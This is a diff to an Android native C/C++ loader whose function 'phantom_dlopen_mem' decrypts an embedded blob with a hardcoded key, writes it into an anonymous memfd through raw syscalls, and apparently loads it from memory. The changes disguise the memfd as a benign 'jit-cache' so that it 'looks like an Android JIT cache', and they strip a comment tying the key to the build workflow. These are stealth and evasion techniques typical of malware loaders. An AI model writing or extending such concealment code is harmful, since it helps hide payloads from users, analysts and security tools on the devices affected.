@@ -13,7 +13,6 @@
 
 #define TAG "mfd"
 
-// fixed key — must match the Python encryption in .github/workflows/build.yml
 static uint64_t derive_key() {
     return 0x4F2A9C1E5B8D7F33ULL;
 }
@@ -26,9 +25,10 @@ static inline void splitmix(uint64_t* s) {
 }
 
 extern "C" void* phantom_dlopen_mem(const uint8_t* enc, size_t sz, const char* name) {
+    (void) name;  // ignored — we always use a benign memfd name
     if (!enc || sz < 64) return nullptr;
 
-    uint8_t* dec = (uint8_t*)malloc(sz);
+    uint8_t* dec = (uint8_t*) malloc(sz);
     if (!dec) return nullptr;
     memcpy(dec, enc, sz);
 
@@ -44,15 +44,16 @@ extern "C" void* phantom_dlopen_mem(const uint8_t* enc, size_t sz, const char* n
         return nullptr;
     }
 
-    long fd_l = raw_syscall2(RS_MEMFD_CREATE, (long)(name ? name : "x"), 0);
+    // benign memfd name — looks like an Android JIT cache
+    long fd_l = raw_syscall2(RS_MEMFD_CREATE, (long) "jit-cache", 0);
     if (fd_l < 0) { free(dec); return nullptr; }
-    int fd = (int)fd_l;
+    int fd = (int) fd_l;
 
     size_t off = 0;
     while (off < sz) {
         long w = raw_syscall3(RS_WRITE, fd, (long)(dec + off), (long)(sz - off));
         if (w <= 0) { raw_syscall1(RS_CLOSE, fd); free(dec); return nullptr; }
-        off += (size_t)w;
+        off += (size_t) w;
     }
     free(dec);
     raw_syscall3(RS_LSEEK, fd, 0, 0);
